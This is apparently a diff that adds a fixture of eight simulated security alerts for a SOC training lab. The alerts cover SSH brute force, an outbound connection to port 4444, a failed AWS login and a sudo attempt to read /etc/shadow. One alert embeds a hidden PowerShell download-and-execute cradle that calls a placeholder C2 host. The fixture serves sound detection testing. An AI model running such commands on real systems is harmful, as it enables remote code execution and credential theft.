@@ -1,0 +1,142 @@
+[
+  {
+    "id": "alert-001",
+    "timestamp": "2026-11-25T10:15:10.000+0000",
+    "agent": {"id": "001", "name": "ubuntu-endpoint-01", "ip": "192.168.64.11"},
+    "rule": {
+      "id": "100110",
+      "level": 10,
+      "description": "Custom SOC: SSH brute-force attack detected (6+ failed logins in 60s from 198.51.100.42)",
+      "groups": ["local", "custom_detections", "brute_force", "authentication_failures"],
+      "mitre": {"id": ["T1110.001"]}
+    },
+    "data": {"srcip": "198.51.100.42", "srcuser": "admin_test"},
+    "full_log": "Nov 25 10:15:10 ubuntu-endpoint-01 sshd[2410]: Failed password for invalid user admin_test from 198.51.100.42 port 55112 ssh2"
+  },
+  {
+    "id": "alert-002",
+    "timestamp": "2026-11-25T10:18:45.000+0000",
+    "agent": {"id": "002", "name": "win-endpoint-01", "ip": "192.168.64.12"},
+    "rule": {
+      "id": "100120",
+      "level": 12,
+      "description": "Custom SOC: Suspicious encoded or hidden PowerShell execution detected",
+      "groups": ["local", "custom_detections", "suspicious_powershell", "windows_powershell"],
+      "mitre": {"id": ["T1059.001", "T1027"]}
+    },
+    "data": {
+      "win": {
+        "system": {"eventID": "4104", "channel": "Microsoft-Windows-PowerShell/Operational"},
+        "eventdata": {
+          "scriptBlockText": "powershell.exe -NoProfile -WindowStyle Hidden -Command IEX (New-Object Net.WebClient).DownloadString('http://c2-test-indicator.example.invalid/stage1.ps1')"
+        }
+      }
+    },
+    "full_log": "PowerShell ScriptBlock execution contacting c2-test-indicator.example.invalid"
+  },
+  {
+    "id": "alert-003",
+    "timestamp": "2026-11-25T10:20:02.000+0000",
+    "agent": {"id": "002", "name": "win-endpoint-01", "ip": "192.168.64.12"},
+    "rule": {
+      "id": "554",
+      "level": 7,
+      "description": "File added to the system.",
+      "groups": ["ossec", "syscheck", "syscheck_entry_added"],
+      "mitre": {"id": ["T1105"]}
+    },
+    "syscheck": {
+      "path": "C:\\Users\\socuser\\Downloads\\lab_test_payload.exe",
+      "md5_after": "deadbeefdeadbeefdeadbeefdeadbeef",
+      "sha256_after": "000000000000000000000000000000000000000000000000000000000000dead"
+    },
+    "full_log": "File 'C:\\Users\\socuser\\Downloads\\lab_test_payload.exe' added"
+  },
+  {
+    "id": "alert-004",
+    "timestamp": "2026-11-25T10:22:30.000+0000",
+    "agent": {"id": "001", "name": "ubuntu-endpoint-01", "ip": "192.168.64.11"},
+    "rule": {
+      "id": "86601",
+      "level": 10,
+      "description": "Suricata: Alert - SOC-LAB Suspicious Outbound Connection to Test C2 Port",
+      "groups": ["ids", "suricata"],
+      "mitre": {"id": ["T1071.001"]}
+    },
+    "data": {
+      "event_type": "alert",
+      "src_ip": "192.168.64.11",
+      "dest_ip": "203.0.113.77",
+      "dest_port": 4444,
+      "alert": {"signature_id": 9000003, "signature": "SOC-LAB Suspicious Outbound Connection to Test C2 Port"}
+    },
+    "full_log": "Suricata alert outbound TCP 192.168.64.11 -> 203.0.113.77:4444"
+  },
+  {
+    "id": "alert-005",
+    "timestamp": "2026-11-25T10:23:12.000+0000",
+    "agent": {"id": "001", "name": "ubuntu-endpoint-01", "ip": "192.168.64.11"},
+    "rule": {
+      "id": "86602",
+      "level": 6,
+      "description": "Suricata: DNS query observed for external domain",
+      "groups": ["ids", "suricata", "dns"],
+      "mitre": {"id": ["T1071.004"]}
+    },
+    "data": {
+      "event_type": "dns",
+      "src_ip": "192.168.64.11",
+      "dns": {"rrname": "phish-sim.example.invalid", "rrtype": "A"}
+    },
+    "full_log": "Suricata DNS query phish-sim.example.invalid"
+  },
+  {
+    "id": "alert-006",
+    "timestamp": "2026-11-25T10:25:00.000+0000",
+    "agent": {"id": "001", "name": "ubuntu-endpoint-01", "ip": "192.168.64.11"},
+    "rule": {
+      "id": "100130",
+      "level": 10,
+      "description": "Custom SOC: Unauthorized sudo privilege escalation attempt on Linux host",
+      "groups": ["local", "custom_detections", "privilege_escalation", "sudo_abuse"],
+      "mitre": {"id": ["T1548.003"]}
+    },
+    "data": {"srcuser": "testguest"},
+    "full_log": "Nov 25 10:25:00 ubuntu-endpoint-01 sudo: testguest : user NOT in sudoers ; COMMAND=/bin/cat /etc/shadow"
+  },
+  {
+    "id": "alert-007",
+    "timestamp": "2026-11-25T10:28:18.000+0000",
+    "agent": {"id": "000", "name": "wazuh-siem", "ip": "127.0.0.1"},
+    "rule": {
+      "id": "100141",
+      "level": 10,
+      "description": "Custom SOC: Unauthorized AWS console login or denied API access detected",
+      "groups": ["local", "custom_detections", "unauthorized_access", "aws_security"],
+      "mitre": {"id": ["T1078"]}
+    },
+    "data": {
+      "aws": {
+        "eventSource": "signin.amazonaws.com",
+        "eventName": "ConsoleLogin",
+        "sourceIPAddress": "198.51.100.42",
+        "responseElements": {"ConsoleLogin": "Failure"}
+      }
+    },
+    "full_log": "AWS CloudTrail ConsoleLogin Failure from 198.51.100.42"
+  },
+  {
+    "id": "alert-008",
+    "timestamp": "2026-11-25T10:30:00.000+0000",
+    "agent": {"id": "001", "name": "ubuntu-endpoint-01", "ip": "192.168.64.11"},
+    "rule": {
+      "id": "5715",
+      "level": 3,
+      "description": "sshd: authentication success.",
+      "groups": ["syslog", "sshd", "authentication_success"],
+      "mitre": {"id": ["T1078"]}
+    },
+    "data": {"srcip": "192.168.64.1", "dstuser": "socadmin"},
+    "full_log": "Accepted publickey for socadmin from 192.168.64.1 port 51000 ssh2"
+  }
+]
